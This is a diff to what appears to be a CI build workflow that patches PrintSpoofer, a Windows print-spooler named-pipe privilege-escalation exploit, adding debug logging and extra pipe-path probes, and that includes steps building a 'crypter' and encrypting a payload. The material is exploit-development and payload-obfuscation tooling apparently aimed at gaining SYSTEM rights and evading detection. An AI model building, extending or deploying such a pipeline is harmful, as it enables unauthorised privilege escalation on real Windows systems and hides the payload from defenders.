@@ -154,6 +154,9 @@ jobs:
                         '\tPlog(L"connect event=%p err=%lu", hSpoolPipeEvent, GetLastError());\n'
                         '\tif (!hSpoolPipeEvent)', 1)
 
+          s = s.replace('// The FILE_FLAG_OVERLAPPED flag is what allows us to create an async pipe.',
+                        'Plog(L"fullname=%s", pwszPipeFullname);\n\t// The FILE_FLAG_OVERLAPPED flag is what allows us to create an async pipe.', 1)
+
           s = s.replace('wprintf(L"InitializeSecurityDescriptor() failed. Error: %d\\n", GetLastError());',
                         'Plog(L"InitSD failed %lu", GetLastError());\n\t\twprintf(L"InitializeSecurityDescriptor() failed. Error: %d\\n", GetLastError());', 1)
 
@@ -161,7 +164,7 @@ jobs:
                         'Plog(L"ConvertSDDL failed %lu", GetLastError());\n\t\twprintf(L"ConvertStringSecurityDescriptorToSecurityDescriptor() failed. Error: %d\\n", GetLastError());', 1)
 
           s = s.replace('wprintf(L"CreateNamedPipe() failed. Error: %d\\n", GetLastError());',
-                        'Plog(L"CreateNamedPipe failed %lu fullname=%s", GetLastError(), pwszPipeFullname);\n\t\twprintf(L"CreateNamedPipe() failed. Error: %d\\n", GetLastError());', 1)
+                        'Plog(L"CreateNamedPipe failed %lu", GetLastError());\n\t\twprintf(L"CreateNamedPipe() failed. Error: %d\\n", GetLastError());', 1)
 
           s = s.replace(
               r'StringCchPrintf(pwszCaptureServer, MAX_PATH, L"\\\\%ws/pipe/%ws", pwszComputerName, pwszPipeName);',
@@ -185,12 +188,24 @@ jobs:
                    '\t\t\tHANDLE hp = CreateFileW(wszP, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
                    '\t\t\tPlog(L"probe unc %s handle=%p err=%lu", wszP, hp, GetLastError());\n'
                    '\t\t\tif (hp != INVALID_HANDLE_VALUE) CloseHandle(hp);\n'
+                   '\t\t\tStringCchPrintf(wszP, MAX_PATH, L"\\\\\\\\%ws/pipe/%ws", wszCn, pwszPipeName);\n'
+                   '\t\t\thp = CreateFileW(wszP, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
+                   '\t\t\tPlog(L"probe uncshort %s handle=%p err=%lu", wszP, hp, GetLastError());\n'
+                   '\t\t\tif (hp != INVALID_HANDLE_VALUE) CloseHandle(hp);\n'
                    '\t\t}\n'
                    '\t\tWCHAR wszL[MAX_PATH] = { 0 };\n'
                    '\t\tStringCchPrintf(wszL, MAX_PATH, L"\\\\\\\\.\\\\pipe\\\\%ws\\\\pipe\\\\spoolss", pwszPipeName);\n'
                    '\t\tHANDLE hl = CreateFileW(wszL, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
                    '\t\tPlog(L"probe local %s handle=%p err=%lu", wszL, hl, GetLastError());\n'
                    '\t\tif (hl != INVALID_HANDLE_VALUE) CloseHandle(hl);\n'
+                   '\t\tStringCchPrintf(wszL, MAX_PATH, L"\\\\\\\\.\\\\pipe\\\\%ws", pwszPipeName);\n'
+                   '\t\tHANDLE hs = CreateFileW(wszL, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
+                   '\t\tPlog(L"probe short %s handle=%p err=%lu", wszL, hs, GetLastError());\n'
+                   '\t\tif (hs != INVALID_HANDLE_VALUE) CloseHandle(hs);\n'
+                   '\t\tStringCchPrintf(wszL, MAX_PATH, L"\\\\Device\\\\NamedPipe\\\\%ws\\\\pipe\\\\spoolss", pwszPipeName);\n'
+                   '\t\tHANDLE hn = CreateFileW(wszL, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
+                   '\t\tPlog(L"probe nt %s handle=%p err=%lu", wszL, hn, GetLastError());\n'
+                   '\t\tif (hn != INVALID_HANDLE_VALUE) CloseHandle(hn);\n'
                    '\t}\n')
           s = s.replace('dwWait = WaitForSingleObject(hSpoolPipeEvent, 5000);', probe, 1)
 
@@ -207,13 +222,15 @@ jobs:
                         'DWORD dwR = DoMain();\n\tPlog(L"wmain done %lu", dwR);\n\tSleep(20000);\n\treturn dwR;', 1)
 
           assert s.count('LoadBatchCmd') == 2
+          assert 'fullname=' in s
           assert 'names: target=' in s
-          assert 'wait result=' in s
           assert 'probe unc ' in s
+          assert 'probe uncshort ' in s
           assert 'probe local ' in s
+          assert 'probe short ' in s
+          assert 'probe nt ' in s
           assert 'create pipe handle=' in s
           assert 'connect event=' in s
-          assert 'CreateNamedPipe failed' in s
           assert 'wmain done' in s
           assert 'createproc ok' in s
           assert s.count('Plog(L"rpc enter")') == 1
@@ -222,7 +239,7 @@ jobs:
           PYEOF
           python patch.py
           grep -c FixUnwind PrintSpoofer/PrintSpoofer.cpp
-          grep -c 'probe local' PrintSpoofer/PrintSpoofer.cpp
+          grep -c 'probe nt' PrintSpoofer/PrintSpoofer.cpp
 
       - name: CRT define
         shell: bash
@@ -264,7 +281,6 @@ jobs:
           $x = Get-ChildItem target\release\*.exe -ErrorAction SilentlyContinue |
                Sort-Object LastWriteTime -Descending | Select-Object -First 1
           if (-not $x) { throw "no crypter binary produced" }
-          Write-Host "crypter: $($x.FullName)"
 
       - name: Encrypt payload
         shell: pwsh
